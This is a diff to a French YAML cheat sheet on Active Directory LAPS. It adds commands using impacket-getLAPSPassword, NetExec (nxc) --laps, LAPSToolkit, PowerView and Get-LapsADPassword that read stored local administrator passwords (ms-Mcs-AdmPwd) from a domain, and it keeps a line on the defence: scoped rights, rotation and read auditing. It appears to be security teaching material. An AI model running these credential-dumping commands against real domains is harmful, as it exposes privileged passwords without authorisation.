@@ -35,5 +35,7 @@ sections:
       - "**Parade** : Windows LAPS avec droits précis, rotation activée, audit des lectures."
   - titre: Outils
     points:
-      - "**LAPSToolkit** : `Find-LAPSDelegatedGroups`, `Get-LAPSComputers`"
-      - "PowerView `Get-DomainObject -Identity poste01 -Properties ms-Mcs-AdmPwd`"
+
+      - "`impacket-getLAPSPassword domaine.lab/utilisateur:motdepasse@10.0.0.10` — tous les `ms-Mcs-AdmPwd` lisibles (`-computer pc01` pour un seul) ; `nxc ldap 10.0.0.10 -u utilisateur -p motdepasse --laps` en équivalent."
+      - "Côté Windows : LAPSToolkit `Find-LAPSDelegatedGroups`, `Find-AdmPwdExtendedRights`, `Get-LAPSComputers` ; PowerView `Get-DomainObject -Identity poste01 -Properties ms-Mcs-AdmPwd`."
+      - "Windows LAPS (nouvelle génération) : `Get-LapsADPassword -Identity PC01 -AsPlainText` avec le module `Laps` — les mots de passe en clair ne sortent que pour les comptes autorisés."
